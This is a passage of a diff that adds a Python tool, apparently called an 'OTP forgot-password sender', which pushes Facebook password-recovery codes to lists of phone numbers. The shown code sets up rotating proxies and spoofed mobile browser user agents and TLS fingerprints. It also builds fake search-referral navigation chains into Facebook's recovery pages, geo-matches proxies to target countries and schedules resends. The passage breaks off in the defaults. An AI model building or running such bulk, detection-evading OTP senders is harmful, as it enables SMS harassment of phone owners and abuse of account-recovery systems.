@@ -1,0 +1,2561 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+  ███████╗██╗██╗   ██╗ █████╗ ███╗   ███╗
+  ██╔════╝██║╚██╗ ██╔╝██╔══██╗████╗ ████║
+  ███████╗██║ ╚████╔╝ ███████║██╔████╔██║
+  ╚════██║██║  ╚██╔╝  ██╔══██║██║╚██╔╝██║
+  ███████║██║   ██║   ██║  ██║██║ ╚═╝ ██║
+  ╚══════╝╚═╝   ╚═╝   ╚═╝  ╚═╝╚═╝     ╚═╝
+        O T P   ::  forgot-password sender  ::  v3.2
+"""
+
+import argparse
+import json
+import os
+import random
+import re
+import shutil
+import string
+import sys
+import threading
+import time
+import uuid
+from concurrent.futures import ThreadPoolExecutor
+from urllib.parse import quote, unquote
+
+# ─────────────────────────── terminal ───────────────────────────
+def _tw():
+    try:
+        return max(30, min(shutil.get_terminal_size((50, 24)).columns - 8, 46))
+    except Exception:
+        return 40
+
+WIDTH = _tw()
+NOCOLOR = bool(os.environ.get("NO_COLOR")) or not sys.stdout.isatty()
+def _c(x):
+    return "" if NOCOLOR else x
+
+R, B, DIM = _c("\033[0m"), _c("\033[1m"), _c("\033[2m")
+GOLD   = _c("\033[38;5;220m")
+AMBER  = _c("\033[38;5;214m")
+BRIGHT = _c("\033[38;5;226m")
+BRONZE = _c("\033[38;5;178m")
+DEEP   = _c("\033[38;5;137m")
+WHEAT  = _c("\033[38;5;223m")
+OKGOLD = _c("\033[38;5;227m")
+BURNT  = _c("\033[38;5;202m")
+TEAL   = _c("\033[38;5;73m")
+ICE    = _c("\033[38;5;159m")
+GY, WH, GR, RD, CY = DEEP, WHEAT, OKGOLD, BURNT, TEAL
+
+os.system("")
+try:
+    sys.stdout.reconfigure(encoding="utf-8", errors="replace")
+except Exception:
+    pass
+
+BASE        = os.path.dirname(os.path.abspath(__file__))
+CONFIG_FILE = os.path.join(BASE, "otp_config.json")
+NUMBER_FILE = os.path.join(BASE, "numbers.txt")
+PROXY_FILE  = os.path.join(BASE, "proxies.txt")
+RESULT_FILE = os.path.join(BASE, "otp_results.txt")
+SENT_FILE   = os.path.join(BASE, "otp_sent.txt")
+DEBUG_LOG   = os.path.join(BASE, "otp_debug.log")
+
+def _chmod600(p):
+    try:
+        os.chmod(p, 0o600)
+    except Exception:
+        pass
+
+def clr():
+    os.system("cls" if os.name == "nt" else "clear")
+
+# ─────────────────────────── animation core ───────────────────────────
+anim_lock = threading.Lock()
+_spin_stop = threading.Event()
+_spin_th = None
+SPIN_ON = False
+SPIN_FRAMES = ["▁", "▂", "▃", "▄", "▅", "▆", "▇", "█", "▇", "▆", "▅", "▄", "▃", "▂"]
+
+def _spin_loop(label):
+    i = 0
+    n = len(SPIN_FRAMES)
+    while not _spin_stop.is_set():
+        seg = "".join(SPIN_FRAMES[(i + k) % n] for k in range(7))
+        with anim_lock:
+            sys.stdout.write("\033[2K\r  " + GOLD + seg + R + " " + DIM + label + R)
+            sys.stdout.flush()
+        i = (i + 1) % n
+        time.sleep(0.055)
+
+def spin_start(label="working"):
+    global _spin_th, SPIN_ON
+    if NOCOLOR:
+        return
+    _spin_stop.clear()
+    SPIN_ON = True
+    _spin_th = threading.Thread(target=_spin_loop, args=(label,), daemon=True)
+    _spin_th.start()
+
+def spin_stop():
+    global _spin_th, SPIN_ON
+    if not SPIN_ON:
+        return
+    _spin_stop.set()
+    if _spin_th:
+        _spin_th.join(timeout=0.5)
+    with anim_lock:
+        sys.stdout.write("\033[2K\r")
+        sys.stdout.flush()
+    SPIN_ON = False
+    _spin_th = None
+
+def w(t="", end="\n"):
+    with anim_lock:
+        if SPIN_ON:
+            sys.stdout.write("\033[2K\r")
+        sys.stdout.write(str(t) + end)
+        sys.stdout.flush()
+
+def _line(t):
+    with anim_lock:
+        sys.stdout.write("\033[2K\r" + str(t) + "\n")
+        sys.stdout.flush()
+
+def _status(t):
+    with anim_lock:
+        sys.stdout.write("\033[2K\r" + str(t))
+        sys.stdout.flush()
+
+def rule(ch="─", n=None, col=None):
+    w((col or GY) + "  " + ch * (n or WIDTH + 2) + R)
+
+def pause():
+    w()
+    try:
+        input(GY + "  ⏎ Press Enter..." + R)
+    except EOFError:
+        pass
+
+def dlog(m):
+    try:
+        with open(DEBUG_LOG, "a", encoding="utf-8") as f:
+            f.write("[%s] %s\n" % (time.strftime("%H:%M:%S"), m))
+    except Exception:
+        pass
+
+def bar(frac, width=None, col=None, empty="░", full="█"):
+    n = width or max(10, min(WIDTH - 14, 30))
+    k = int(max(0.0, min(1.0, frac)) * n)
+    return (col or GOLD) + full * k + GY + empty * (n - k) + R
+
+# ─────────────────────────── curl_cffi ───────────────────────────
+HAVE_CFFI = False
+try:
+    from curl_cffi import requests as cffi_requests
+    HAVE_CFFI = True
+except Exception:
+    pass
+
+import requests as plain_requests
+
+def _imp_targets(pref):
+    if not HAVE_CFFI:
+        return []
+    try:
+        from curl_cffi.requests import BrowserType
+        sup = {b.value for b in BrowserType}
+    except Exception:
+        return pref
+    return [t for t in pref if t in sup]
+
+# ─────────────────────────── proxy parser ───────────────────────────
+def parse_proxy(line):
+    s = (line or "").strip()
+    if not s or s.startswith("#"):
+        return None
+    s = s.split("#", 1)[0].strip()
+    if not s:
+        return None
+
+    scheme = "http"
+    if "://" in s:
+        sch, rest = s.split("://", 1)
+        sch = sch.strip().lower()
+        if sch in ("http", "https", "socks4", "socks5", "socks5h"):
+            scheme = "socks5h" if sch == "socks5" else sch
+        s = rest.strip()
+
+    s = s.strip().strip("/")
+    s = s.replace("@", ":").replace("|", ":").replace(";", ":")
+    parts = [p.strip() for p in s.split(":") if p.strip()]
+    if len(parts) < 2:
+        return None
+
+    user = pw = ""
+    host = port = ""
+
+    if len(parts) >= 4:
+        if parts[1].isdigit():
+            host, port, user, pw = parts[0], parts[1], parts[2], parts[3]
+        elif parts[3].isdigit():
+            user, pw, host, port = parts[0], parts[1], parts[2], parts[3]
+        else:
+            return None
+    elif len(parts) == 3:
+        if parts[1].isdigit():
+            host, port, user = parts[0], parts[1], parts[2]
+        elif parts[2].isdigit():
+            user, host, port = parts[0], parts[1], parts[2]
+        else:
+            return None
+    else:
+        if not parts[1].isdigit():
+            return None
+        host, port = parts
+
+    if not host or not port.isdigit():
+        return None
+    if not (0 < int(port) < 65536):
+        return None
+
+    auth = ""
+    if user:
+        auth = quote(user, safe="") + ":" + quote(pw, safe="") + "@"
+    return "%s://%s%s:%s" % (scheme, auth, host, port)
+
+def load_proxies():
+    out = []
+    try:
+        with open(PROXY_FILE) as f:
+            for l in f:
+                p = parse_proxy(l)
+                if p and p not in out:
+                    out.append(p)
+    except Exception:
+        pass
+    return out
+
+def proxy_report():
+    good, bad = 0, 0
+    try:
+        with open(PROXY_FILE) as f:
+            for l in f:
+                if not l.strip() or l.strip().startswith("#"):
+                    continue
+                if parse_proxy(l):
+                    good += 1
+                else:
+                    bad += 1
+    except Exception:
+        pass
+    return good, bad
+
+def is_proxy_err(txt):
+    n = (txt or "").lower()
+    keys = ("proxyerror", "curl: (5)", "curl: (7)", "curl: (35)", "curl: (52)",
+            "curl: (56)", "unsupported proxy", "couldn't connect to proxy",
+            "failed to perform", "ssl error", "connection refused",
+            "failed to connect", "recv failure", "tls")
+    return any(k in n for k in keys)
+
+# ─────────────────────────── browser profiles ───────────────────────────
+BROWSERS = {
+    "samsung": {
+        "label": "Samsung Internet",
+        "uas": [
+            "Mozilla/5.0 (Linux; Android 14; SM-S928B) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/27.0 Chrome/131.0.0.0 Mobile Safari/537.36",
+            "Mozilla/5.0 (Linux; Android 13; SM-A546B) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/24.0 Chrome/122.0.0.0 Mobile Safari/537.36",
+            "Mozilla/5.0 (Linux; Android 14; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/26.0 Chrome/128.0.0.0 Mobile Safari/537.36",
+        ],
+        "imp": ["chrome131_android", "chrome124", "chrome120"],
+        "ch_ua": '"Samsung Internet";v="27.0", "Chromium";v="131", "Not_A Brand";v="24"',
+        "platform": "Android",
+        "mobile": True,
+    },
+    "chrome": {
+        "label": "Chrome Android",
+        "uas": [
+            "Mozilla/5.0 (Linux; Android 14; Pixel 8 Pro) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.7103.93 Mobile Safari/537.36",
+            "Mozilla/5.0 (Linux; Android 13; SM-S911B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.6613.127 Mobile Safari/537.36",
+            "Mozilla/5.0 (Linux; Android 14; SM-A546B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.6943.137 Mobile Safari/537.36",
+        ],
+        "imp": ["chrome131_android", "chrome124", "chrome120"],
+        "ch_ua": '"Chromium";v="136", "Not_A Brand";v="24"',
+        "platform": "Android",
+        "mobile": True,
+    },
+    "via": {
+        "label": "Via Browser",
+        "uas": [
+            "Mozilla/5.0 (Linux; Android 13; SM-A125F Build/TP1A.220624.014; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/116.0.0.0 Mobile Safari/537.36 ViaBrowser/4.8.2",
+            "Mozilla/5.0 (Linux; Android 12; M2101K6G Build/SKQ1.211019.001; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/110.0.0.0 Mobile Safari/537.36 ViaBrowser/4.5.3",
+        ],
+        "imp": ["chrome116", "chrome110"],
+        "ch_ua": '"Chromium";v="116", "Not_A Brand";v="24"',
+        "platform": "Android",
+        "mobile": True,
+    },
+    "safari": {
+        "label": "Safari iOS",
+        "uas": [
+            "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Mobile/15E148 Safari/604.1",
+            "Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6 Mobile/15E148 Safari/604.1",
+        ],
+        "imp": ["safari17_0", "safari15_5"],
+        "ch_ua": "",
+        "platform": "iOS",
+        "mobile": True,
+    },
+    "firefox": {
+        "label": "Firefox Android",
+        "uas": [
+            "Mozilla/5.0 (Android 14; Mobile; rv:132.0) Gecko/132.0 Firefox/132.0",
+            "Mozilla/5.0 (Android 13; Mobile; rv:121.0) Gecko/121.0 Firefox/121.0",
+        ],
+        "imp": ["firefox133", "firefox110"],
+        "ch_ua": "",
+        "platform": "Android",
+        "mobile": True,
+    },
+    "edge": {
+        "label": "Edge Android",
+        "uas": [
+            "Mozilla/5.0 (Linux; Android 14; SM-S928B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Mobile Safari/537.36 EdgA/131.0.2903.87",
+            "Mozilla/5.0 (Linux; Android 13; SM-A546B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36 EdgA/124.0.2478.71",
+        ],
+        "imp": ["chrome131_android", "chrome124"],
+        "ch_ua": '"Microsoft Edge";v="131", "Chromium";v="131", "Not_A Brand";v="24"',
+        "platform": "Android",
+        "mobile": True,
+    },
+    "opera": {
+        "label": "Opera Mini",
+        "uas": [
+            "Opera/9.80 (Android; Opera Mini/36.2.2254/119.132; U; en) Presto/2.12.423 Version/12.16",
+            "Opera/9.80 (Android; Opera Mini/35.0.2254/115.75; U; en) Presto/2.12.423 Version/12.16",
+        ],
+        "imp": ["chrome110", "chrome99_android"],
+        "ch_ua": "",
+        "platform": "Android",
+        "mobile": True,
+    },
+    "uc": {
+        "label": "UC Browser",
+        "uas": [
+            "Mozilla/5.0 (Linux; U; Android 13; en-US; SM-A125F Build/TP1A.220624.014) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/100.0.4896.127 UCBrowser/13.8.0.1310 Mobile Safari/537.36",
+            "Mozilla/5.0 (Linux; U; Android 12; en-US; M2101K6G Build/SKQ1.211019.001) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/98.0.4758.101 UCBrowser/13.4.2.1306 Mobile Safari/537.36",
+        ],
+        "imp": ["chrome110", "chrome99_android"],
+        "ch_ua": "",
+        "platform": "Android",
+        "mobile": True,
+    },
+}
+
+BROWSER_ORDER = ["samsung", "chrome", "via", "safari", "firefox", "edge", "opera", "uc"]
+
+def pick_profile(cfg):
+    key = cfg.get("browser") or "random"
+    if key == "random" or key not in BROWSERS:
+        key = random.choice(BROWSER_ORDER)
+    return BROWSERS[key], key
+
+# ─────────────────────────── channels ───────────────────────────
+CHANNELS = {
+    "sms":       "SMS  ·  mobile CAA",
+    "code_lite": "FB LITE  ·  fast route",
+    "browser":   "BROWSER  ·  web API",
+    "messenger": "MESSENGER  ·  app route",
+}
+CHANNEL_ORDER = ["sms", "code_lite", "browser", "messenger"]
+
+def chan_label(cfg):
+    return CHANNELS.get(cfg.get("engine"), "SMS")
+
+# ─────────────────────────── navigation chains ───────────────────────────
+CHAINS_M = [
+    ["https://www.google.com/search?q=facebook+forgot+password",
+     "https://m.facebook.com/",
+     "https://m.facebook.com/login/identify/?ctx=recover"],
+    ["https://m.facebook.com/",
+     "https://m.facebook.com/login.php",
+     "https://m.facebook.com/login/identify/?ctx=recover"],
+    ["https://mbasic.facebook.com/",
+     "https://m.facebook.com/login/identify/?ctx=recover"],
+    ["https://www.google.com/search?q=facebook+recover+account",
+     "https://m.facebook.com/login/identify/?ctx=recover&refid=8"],
+    ["https://m.facebook.com/",
+     "https://m.facebook.com/recover/initiate/?ars=facebook_login"],
+]
+CHAINS_LITE = [
+    ["https://m.facebook.com/",
+     "https://m.facebook.com/login/identify/?ctx=recover"],
+    ["https://mbasic.facebook.com/login/identify/?ctx=recover"],
+    ["https://m.facebook.com/recover/initiate/?ars=facebook_login"],
+]
+CHAINS_MSGR_M = [
+    ["https://www.google.com/search?q=facebook+messenger+recover+account",
+     "https://www.messenger.com/",
+     "https://m.facebook.com/login/identify/?ctx=recover"],
+    ["https://www.messenger.com/",
+     "https://m.facebook.com/login/identify/?ctx=recover&ref=messenger"],
+    ["https://m.me/",
+     "https://m.facebook.com/login/identify/?ctx=recover"],
+]
+CHAINS_W = [
+    ["https://www.google.com/search?q=facebook+forgot+password",
+     "https://www.facebook.com/",
+     "https://www.facebook.com/recover/initiate/?ars=facebook_login"],
+    ["https://www.facebook.com/",
+     "https://www.facebook.com/login.php",
+     "https://www.facebook.com/recover/initiate/?ars=facebook_login"],
+    ["https://www.bing.com/search?q=facebook+account+recovery",
+     "https://www.facebook.com/recover/initiate/?ars=facebook_login"],
+]
+
+# ─────────────────────────── language ───────────────────────────
+LANG_MAP = {
+    "880": ("bn-BD,bn;q=0.9,en-US;q=0.8", "bn_BD"),
+    "91":  ("hi-IN,hi;q=0.9,en-US;q=0.8", "hi_IN"),
+    "92":  ("ur-PK,ur;q=0.9,en-US;q=0.8", "ur_PK"),
+    "94":  ("si-LK,si;q=0.9,en-US;q=0.8", "si_LK"),
+    "977": ("ne-NP,ne;q=0.9,en-US;q=0.8", "ne_NP"),
+    "1":   ("en-US,en;q=0.9", "en_US"),
+    "44":  ("en-GB,en;q=0.9,en-US;q=0.8", "en_GB"),
+    "61":  ("en-AU,en;q=0.9,en-US;q=0.8", "en_GB"),
+    "62":  ("id-ID,id;q=0.9,en-US;q=0.8", "id_ID"),
+    "60":  ("ms-MY,ms;q=0.9,en-US;q=0.8", "ms_MY"),
+    "65":  ("en-SG,en;q=0.9", "en_US"),
+    "66":  ("th-TH,th;q=0.9,en-US;q=0.8", "th_TH"),
+    "84":  ("vi-VN,vi;q=0.9,en-US;q=0.8", "vi_VN"),
+    "63":  ("fil-PH,fil;q=0.9,en-US;q=0.8", "en_PH"),
+    "95":  ("my-MM,my;q=0.9,en-US;q=0.8", "en_US"),
+    "971": ("ar-AE,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "966": ("ar-SA,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "974": ("ar-QA,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "965": ("ar-KW,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "968": ("ar-OM,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "973": ("ar-BH,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "20":  ("ar-EG,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "234": ("en-NG,en;q=0.9", "en_US"),
+    "254": ("sw-KE,sw;q=0.9,en-US;q=0.8", "en_US"),
+    "255": ("sw-TZ,sw;q=0.9,en-US;q=0.8", "en_US"),
+    "256": ("en-UG,en;q=0.9", "en_US"),
+    "27":  ("en-ZA,en;q=0.9,af;q=0.8", "en_GB"),
+    "233": ("en-GH,en;q=0.9", "en_US"),
+    "212": ("ar-MA,ar;q=0.9,fr;q=0.8", "ar_AR"),
+    "213": ("ar-DZ,ar;q=0.9,fr;q=0.8", "ar_AR"),
+    "216": ("ar-TN,ar;q=0.9,fr;q=0.8", "ar_AR"),
+    "218": ("ar-LY,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "249": ("ar-SD,ar;q=0.9,en-US;q=0.8", "ar_AR"),
+    "211": ("en-SS,en;q=0.9", "en_US"),
+    "291": ("ti-ER,en;q=0.9", "en_US"),
+    "90":  ("tr-TR,tr;q=0.9,en-US;q=0.8", "tr_TR"),
+    "98":  ("fa-IR,fa;q=0.9,en-US;q=0.8", "fa_IR"),
+    "7":   ("ru-RU,ru;q=0.9,en-US;q=0.8", "ru_RU"),
+    "380": ("uk-UA,uk;q=0.9,ru;q=0.8", "uk_UA"),
+    "48":  ("pl-PL,pl;q=0.9,en-US;q=0.8", "pl_PL"),
+    "49":  ("de-DE,de;q=0.9,en-US;q=0.8", "de_DE"),
+    "33":  ("fr-FR,fr;q=0.9,en-US;q=0.8", "fr_FR"),
+    "39":  ("it-IT,it;q=0.9,en-US;q=0.8", "it_IT"),
+    "34":  ("es-ES,es;q=0.9,en-US;q=0.8", "es_ES"),
+    "351": ("pt-PT,pt;q=0.9,en-US;q=0.8", "pt_PT"),
+    "55":  ("pt-BR,pt;q=0.9,en-US;q=0.8", "pt_BR"),
+    "52":  ("es-MX,es;q=0.9,en-US;q=0.8", "es_LA"),
+    "54":  ("es-AR,es;q=0.9,en-US;q=0.8", "es_LA"),
+    "57":  ("es-CO,es;q=0.9,en-US;q=0.8", "es_LA"),
+    "31":  ("nl-NL,nl;q=0.9,en-US;q=0.8", "nl_NL"),
+    "46":  ("sv-SE,sv;q=0.9,en-US;q=0.8", "sv_SE"),
+    "47":  ("nb-NO,nb;q=0.9,en-US;q=0.8", "nb_NO"),
+    "45":  ("da-DK,da;q=0.9,en-US;q=0.8", "da_DK"),
+    "358": ("fi-FI,fi;q=0.9,en-US;q=0.8", "fi_FI"),
+    "30":  ("el-GR,el;q=0.9,en-US;q=0.8", "el_GR"),
+    "420": ("cs-CZ,cs;q=0.9,en-US;q=0.8", "cs_CZ"),
+    "36":  ("hu-HU,hu;q=0.9,en-US;q=0.8", "hu_HU"),
+    "40":  ("ro-RO,ro;q=0.9,en-US;q=0.8", "ro_RO"),
+    "359": ("bg-BG,bg;q=0.9,en-US;q=0.8", "bg_BG"),
+    "385": ("hr-HR,hr;q=0.9,en-US;q=0.8", "hr_HR"),
+    "386": ("sl-SI,sl;q=0.9,en-US;q=0.8", "sl_SI"),
+    "421": ("sk-SK,sk;q=0.9,en-US;q=0.8", "sk_SK"),
+    "370": ("lt-LT,lt;q=0.9,en-US;q=0.8", "lt_LT"),
+    "371": ("lv-LV,lv;q=0.9,en-US;q=0.8", "lv_LV"),
+    "372": ("et-EE,et;q=0.9,en-US;q=0.8", "et_EE"),
+    "972": ("he-IL,he;q=0.9,en-US;q=0.8", "he_IL"),
+    "86":  ("zh-CN,zh;q=0.9,en-US;q=0.8", "zh_CN"),
+    "852": ("zh-HK,zh;q=0.9,en-US;q=0.8", "zh_HK"),
+    "886": ("zh-TW,zh;q=0.9,en-US;q=0.8", "zh_TW"),
+    "81":  ("ja-JP,ja;q=0.9,en-US;q=0.8", "ja_JP"),
+    "82":  ("ko-KR,ko;q=0.9,en-US;q=0.8", "ko_KR"),
+    "64":  ("en-NZ,en;q=0.9", "en_GB"),
+    "353": ("en-IE,en;q=0.9", "en_GB"),
+    "43":  ("de-AT,de;q=0.9,en-US;q=0.8", "de_DE"),
+    "41":  ("de-CH,de;q=0.9,en-US;q=0.8", "de_DE"),
+}
+DEFAULT_LANG = ("en-US,en;q=0.9", "en_US")
+
+# ─────────────────────────── all countries ───────────────────────────
+COUNTRIES = [
+    ("93", "AF", "Afghanistan"), ("355", "AL", "Albania"), ("213", "DZ", "Algeria"),
+    ("376", "AD", "Andorra"), ("244", "AO", "Angola"), ("54", "AR", "Argentina"),
+    ("374", "AM", "Armenia"), ("297", "AW", "Aruba"), ("61", "AU", "Australia"),
+    ("43", "AT", "Austria"), ("994", "AZ", "Azerbaijan"), ("1242", "BS", "Bahamas"),
+    ("973", "BH", "Bahrain"), ("880", "BD", "Bangladesh"), ("1246", "BB", "Barbados"),
+    ("375", "BY", "Belarus"), ("32", "BE", "Belgium"), ("501", "BZ", "Belize"),
+    ("229", "BJ", "Benin"), ("1441", "BM", "Bermuda"), ("975", "BT", "Bhutan"),
+    ("591", "BO", "Bolivia"), ("387", "BA", "Bosnia"), ("267", "BW", "Botswana"),
+    ("55", "BR", "Brazil"), ("673", "BN", "Brunei"), ("359", "BG", "Bulgaria"),
+    ("226", "BF", "Burkina Faso"), ("257", "BI", "Burundi"), ("855", "KH", "Cambodia"),
+    ("237", "CM", "Cameroon"), ("1", "US", "United States"), ("1", "CA", "Canada"),
+    ("238", "CV", "Cape Verde"), ("1345", "KY", "Cayman Islands"),
+    ("236", "CF", "Central African Republic"), ("235", "TD", "Chad"), ("56", "CL", "Chile"),
+    ("86", "CN", "China"), ("57", "CO", "Colombia"), ("269", "KM", "Comoros"),
+    ("242", "CG", "Congo"), ("243", "CD", "Congo DR"), ("506", "CR", "Costa Rica"),
+    ("385", "HR", "Croatia"), ("53", "CU", "Cuba"), ("357", "CY", "Cyprus"),
+    ("420", "CZ", "Czechia"), ("45", "DK", "Denmark"), ("253", "DJ", "Djibouti"),
+    ("1767", "DM", "Dominica"), ("1809", "DO", "Dominican Republic"), ("593", "EC", "Ecuador"),
+    ("20", "EG", "Egypt"), ("503", "SV", "El Salvador"), ("240", "GQ", "Equatorial Guinea"),
+    ("291", "ER", "Eritrea"), ("372", "EE", "Estonia"), ("268", "SZ", "Eswatini"),
+    ("251", "ET", "Ethiopia"), ("679", "FJ", "Fiji"), ("358", "FI", "Finland"),
+    ("33", "FR", "France"), ("241", "GA", "Gabon"), ("220", "GM", "Gambia"),
+    ("995", "GE", "Georgia"), ("49", "DE", "Germany"), ("233", "GH", "Ghana"),
+    ("350", "GI", "Gibraltar"), ("30", "GR", "Greece"), ("299", "GL", "Greenland"),
+    ("1473", "GD", "Grenada"), ("502", "GT", "Guatemala"), ("224", "GN", "Guinea"),
+    ("245", "GW", "Guinea-Bissau"), ("592", "GY", "Guyana"), ("509", "HT", "Haiti"),
+    ("504", "HN", "Honduras"), ("852", "HK", "Hong Kong"), ("36", "HU", "Hungary"),
+    ("354", "IS", "Iceland"), ("91", "IN", "India"), ("62", "ID", "Indonesia"),
+    ("98", "IR", "Iran"), ("964", "IQ", "Iraq"), ("353", "IE", "Ireland"),
+    ("972", "IL", "Israel"), ("39", "IT", "Italy"), ("225", "CI", "Ivory Coast"),
+    ("1876", "JM", "Jamaica"), ("81", "JP", "Japan"), ("962", "JO", "Jordan"),
+    ("7", "KZ", "Kazakhstan"), ("254", "KE", "Kenya"), ("686", "KI", "Kiribati"),
+    ("383", "XK", "Kosovo"), ("965", "KW", "Kuwait"), ("996", "KG", "Kyrgyzstan"),
+    ("856", "LA", "Laos"), ("371", "LV", "Latvia"), ("961", "LB", "Lebanon"),
+    ("266", "LS", "Lesotho"), ("231", "LR", "Liberia"), ("218", "LY", "Libya"),
+    ("423", "LI", "Liechtenstein"), ("370", "LT", "Lithuania"), ("352", "LU", "Luxembourg"),
+    ("853", "MO", "Macau"), ("261", "MG", "Madagascar"), ("265", "MW", "Malawi"),
+    ("60", "MY", "Malaysia"), ("960", "MV", "Maldives"), ("223", "ML", "Mali"),
+    ("356", "MT", "Malta"), ("692", "MH", "Marshall Islands"), ("222", "MR", "Mauritania"),
+    ("230", "MU", "Mauritius"), ("52", "MX", "Mexico"), ("691", "FM", "Micronesia"),
+    ("373", "MD", "Moldova"), ("377", "MC", "Monaco"), ("976", "MN", "Mongolia"),
+    ("382", "ME", "Montenegro"), ("212", "MA", "Morocco"), ("258", "MZ", "Mozambique"),
+    ("95", "MM", "Myanmar"), ("264", "NA", "Namibia"), ("674", "NR", "Nauru"),
+    ("977", "NP", "Nepal"), ("31", "NL", "Netherlands"), ("64", "NZ", "New Zealand"),
+    ("505", "NI", "Nicaragua"), ("227", "NE", "Niger"), ("234", "NG", "Nigeria"),
+    ("389", "MK", "North Macedonia"), ("47", "NO", "Norway"), ("968", "OM", "Oman"),
+    ("92", "PK", "Pakistan"), ("680", "PW", "Palau"), ("970", "PS", "Palestine"),
+    ("507", "PA", "Panama"), ("675", "PG", "Papua New Guinea"), ("595", "PY", "Paraguay"),
+    ("51", "PE", "Peru"), ("63", "PH", "Philippines"), ("48", "PL", "Poland"),
+    ("351", "PT", "Portugal"), ("1787", "PR", "Puerto Rico"), ("974", "QA", "Qatar"),
+    ("40", "RO", "Romania"), ("7", "RU", "Russia"), ("250", "RW", "Rwanda"),
+    ("1869", "KN", "Saint Kitts"), ("1758", "LC", "Saint Lucia"),
+    ("1784", "VC", "Saint Vincent"), ("685", "WS", "Samoa"), ("378", "SM", "San Marino"),
+    ("966", "SA", "Saudi Arabia"), ("221", "SN", "Senegal"), ("381", "RS", "Serbia"),
+    ("248", "SC", "Seychelles"), ("232", "SL", "Sierra Leone"), ("65", "SG", "Singapore"),
+    ("421", "SK", "Slovakia"), ("386", "SI", "Slovenia"), ("677", "SB", "Solomon Islands"),
+    ("252", "SO", "Somalia"), ("27", "ZA", "South Africa"), ("82", "KR", "South Korea"),
+    ("211", "SS", "South Sudan"), ("34", "ES", "Spain"), ("94", "LK", "Sri Lanka"),
+    ("249", "SD", "Sudan"), ("597", "SR", "Suriname"), ("46", "SE", "Sweden"),
+    ("41", "CH", "Switzerland"), ("963", "SY", "Syria"), ("886", "TW", "Taiwan"),
+    ("992", "TJ", "Tajikistan"), ("255", "TZ", "Tanzania"), ("66", "TH", "Thailand"),
+    ("670", "TL", "Timor-Leste"), ("228", "TG", "Togo"), ("676", "TO", "Tonga"),
+    ("1868", "TT", "Trinidad"), ("216", "TN", "Tunisia"), ("90", "TR", "Turkey"),
+    ("993", "TM", "Turkmenistan"), ("1649", "TC", "Turks & Caicos"), ("688", "TV", "Tuvalu"),
+    ("256", "UG", "Uganda"), ("380", "UA", "Ukraine"), ("971", "AE", "UAE"),
+    ("44", "GB", "United Kingdom"), ("598", "UY", "Uruguay"), ("998", "UZ", "Uzbekistan"),
+    ("678", "VU", "Vanuatu"), ("379", "VA", "Vatican"), ("58", "VE", "Venezuela"),
+    ("84", "VN", "Vietnam"), ("967", "YE", "Yemen"), ("260", "ZM", "Zambia"),
+    ("263", "ZW", "Zimbabwe"),
+]
+PAGE = 15
+
+ISO_OF = {}
+for _c, _iso, _n in COUNTRIES:
+    ISO_OF.setdefault(_c, _iso)
+
+KNOWN_CC = sorted(set(LANG_MAP) | set(ISO_OF), key=len, reverse=True)
+
+def lang_for(cc):
+    return LANG_MAP.get(cc, DEFAULT_LANG)
+
+def iso_of(cc):
+    return ISO_OF.get(str(cc), "")
+
+GEO_FAMILY = [
+    {"BD", "IN", "PK", "LK", "NP", "BT", "MM"},
+    {"US", "CA"},
+    {"AE", "SA", "QA", "KW", "OM", "BH"},
+    {"EG", "LY", "SD", "SS", "ER", "TD", "CF", "ET"},
+    {"GB", "IE"},
+    {"DE", "AT", "CH"},
+    {"FR", "BE", "LU"},
+    {"ID", "MY", "SG"},
+    {"MA", "DZ", "TN"},
+    {"IT", "ES", "PT", "GR", "MT"},
+]
+
+def geo_ok(ip_iso, num_iso):
+    if not ip_iso or not num_iso:
+        return True
+    if ip_iso == num_iso:
+        return True
+    for fam in GEO_FAMILY:
+        if ip_iso in fam and num_iso in fam:
+            return True
+    return False
+
+def country_label(cfg):
+    cc = str(cfg.get("default_cc") or "880")
+    iso = str(cfg.get("default_iso") or iso_of(cc))
+    for c, i2, name in COUNTRIES:
+        if c == cc and i2 == iso:
+            return "%s (+%s)" % (name, c)
+    for c, i2, name in COUNTRIES:
+        if c == cc:
+            return "%s (+%s)" % (name, c)
+    return "+" + cc
+
+def find_country(q):
+    q = (q or "").strip().lower().lstrip("+")
+    if not q:
+        return None
+    for c, iso, name in COUNTRIES:
+        if q == c:
+            return (c, iso, name)
+    for c, iso, name in COUNTRIES:
+        if q == iso.lower():
+            return (c, iso, name)
+    for c, iso, name in COUNTRIES:
+        if name.lower().startswith(q):
+            return (c, iso, name)
+    for c, iso, name in COUNTRIES:
+        if q in name.lower():
+            return (c, iso, name)
+    return None
+
+# ─────────────────────────── config ───────────────────────────
+DEFAULTS = {
+    "engine": "sms",
+    "browser": "random",
+    "lang_mode": "auto",
+    "lang_fixed": "en-US",
+    "proxy_mode": "direct",
+    "proxy_single": "",
+    "threads": 1,
+    "delay": 4.0,
+    "timeout": 25,
+    "resend": 1,
+    "resend_wait_min": 28,
+    "resend_wait_max": 48,
+    "strict_geo": False,
+    "default_cc": "880",
+    "default_iso": "BD",
+    "rotate_ua": True,
